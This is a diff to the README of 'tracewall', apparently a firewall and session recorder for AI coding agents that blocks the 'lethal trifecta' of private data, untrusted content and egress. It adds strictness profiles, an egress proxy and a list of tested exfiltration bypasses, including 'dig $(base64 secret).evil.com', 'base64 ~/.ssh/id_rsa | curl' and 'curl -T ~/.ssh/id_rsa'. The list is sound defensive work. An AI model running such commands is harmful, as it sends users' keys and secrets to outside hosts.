@@ -51,6 +51,45 @@ To actually block the trifecta (not just warn):
 tracewall mode enforce
 ```
 
+### Choose your strictness level
+
+Enforcement has three profiles. Pick the one that matches how much you trust the
+agents you run — the default blocks almost nothing you didn't mean to.
+
+| Profile | What it blocks | For |
+|---|---|---|
+| `standard` *(default)* | Only the full lethal trifecta (private + untrusted + egress). Near-zero false positives. | Everyday interactive use. |
+| `strict` | Also blocks a single call that ships a secret straight off the machine, and private-data egress after any untrusted exposure. | Agents that touch the web and your files. |
+| `paranoid` | Also blocks **any** egress once the session has read private data at all. | Shell-access agents run unattended. |
+
+```bash
+tracewall profile strict      # get/set the level
+```
+
+### Socket-level enforcement (egress proxy)
+
+The hook decides *before* a tool runs, by reading the command — fast, but its
+egress recognition is heuristic. The proxy is a second, independent layer:
+route the agent's HTTP(S) traffic through it and connections are judged by their
+actual destination, which no shell obfuscation can hide.
+
+```bash
+tracewall proxy --port 8899
+# then run your agent with:
+export HTTPS_PROXY=http://127.0.0.1:8899 HTTP_PROXY=http://127.0.0.1:8899
+```
+
+In `paranoid` profile this is deny-by-default — only allowlisted hosts are
+reachable. Otherwise it blocks non-allowlisted egress during the live trifecta
+window (once the session holds private data + untrusted content).
+
+> **Scope, honestly:** the proxy catches HTTP(S) clients that honour `*_PROXY`
+> (curl, wget, httpie, requests, most SDKs). Raw-socket channels that ignore it
+> — `nc`, bash `/dev/tcp`, DNS exfil — are caught by the hook's pattern layer
+> instead. The two are complementary; neither alone is a complete network jail,
+> and tracewall doesn't pretend otherwise. Full OS-level egress lockdown
+> (pf/nftables) is out of scope for a zero-dep, no-root tool.
+
 ## See it work
 
 ```bash
@@ -82,6 +121,39 @@ tracewall replay <id>
 This is the thing no standalone guardrail could do: prove a policy works by
 running it against real recorded attacks.
 
+### See what the agent changed
+
+Beyond *decisions*, tracewall captures the *environment*: file contents before
+and after each write, and the bodies of responses the agent received, stored as
+scrubbed, deduplicated, content-addressed blobs. So you can reconstruct exactly
+what an agent changed on disk:
+
+```bash
+tracewall diff <id>     # unified diff of every file the agent wrote
+```
+
+This is the foundation for true replay — re-executing a recorded run and diffing
+or forking it (roadmap v0.4). Toggle capture with `"capture": false` in config.
+
+## Tested against real bypasses
+
+A firewall's only honest claim is the set of attacks it survives — so that set is
+version-controlled. [`tests/test_attacks.py`](tests/test_attacks.py) is an
+adversarial corpus of exfiltration techniques that dodge naïve `curl -X POST`
+matching, and every one is asserted blocked on each commit:
+
+- shell-escaped binaries — `cur\l`, `c""url`, `/usr/bin/curl`
+- interpreters as network clients — `python -c 'import urllib…'`, node, perl, ruby, php
+- raw sockets with no binary at all — bash `> /dev/tcp/host/port`
+- DNS-channel exfiltration — `dig $(base64 secret).evil.com`
+- encode-then-send obfuscation — `base64 ~/.ssh/id_rsa | curl …`
+- one-shot secret uploads — `curl -T ~/.ssh/id_rsa`, `scp`, `nc < key`
+- multi-step splits — write the secret now, "innocently" upload it later
+  (caught by session-level taint, not per-call matching)
+
+Found a bypass? [Open an issue](https://github.com/vinayjogani/tracewall/issues) —
+it becomes a test.
+
 ## How it works
 
 ```
@@ -92,12 +164,18 @@ Claude Code ──PreToolUse──▶ tracewall hook ──▶ taint.analyze()  
 ```
 
 - **`taint.py`** — heuristic, conservative, user-extensible. Reading a file →
-  `private_data`. `WebFetch`/`WebSearch` → `untrusted_content`. `curl -X POST`,
-  `git push`, `mcp__*__send_*` → attempts `external_comms`.
+  `private_data`. `WebFetch`/`WebSearch` → `untrusted_content`. Egress detection
+  is hardened against obfuscation (see the attack corpus above): it normalises
+  shell escapes/quotes, recognises interpreter-based network clients, bash
+  `/dev/tcp`, DNS tools, and encode-then-send pipelines — not just literal
+  `curl -X POST`, `git push`, `mcp__*__send_*`.
 - **`policy.py`** — deterministic. The headline rule is the lethal trifecta; a
   stateless firewall literally can't implement it because it needs session
   history. Enforce, don't classify — no ML verdict to jailbreak.
-- **`session.py`** — the event log is the source of truth; state is always folded.
+- **`session.py`** — the event log is the source of truth; state is always
+  folded. Recorded data is scrubbed before it hits disk (PEM key bodies, AWS/
+  GitHub/Slack/OpenAI tokens, JWTs, bearer headers) so a shared session never
+  leaks a credential.
 
 ### Configuration
 
@@ -106,6 +184,7 @@ Claude Code ──PreToolUse──▶ tracewall hook ──▶ taint.analyze()  
 ```json
 {
   "mode": "audit",
+  "profile": "standard",
   "egress_allowlist": ["telemetry.internal.corp"],
   "rules": [
     {"name": "no-rm-rf", "tool": "Bash", "pattern": "rm\\s+-rf"},
@@ -117,11 +196,10 @@ Claude Code ──PreToolUse──▶ tracewall hook ──▶ taint.analyze()  
 
 ## Roadmap
 
-v0.1 (this release) records and evaluates at the **event level**. The path from
-here:
-
-- **v0.2 — environment capture.** Snapshot files touched and network responses
-  (copy-on-write) so replay can re-execute, not just re-decide.
+- **v0.1 — event-level record + firewall.** ✅ Shipped.
+- **v0.2 — hardened enforcement + environment capture.** ✅ This release:
+  obfuscation-resistant detection, strictness profiles, the egress proxy, and
+  content capture (file pre/post images + response bodies) with `tracewall diff`.
 - **v0.3 — more harnesses.** OpenAI Codex, OpenClaw, and a generic MCP proxy so
   one policy governs every agent you run.
 - **v0.4 — diff & fork.** Re-run a recorded session against a new model or patched
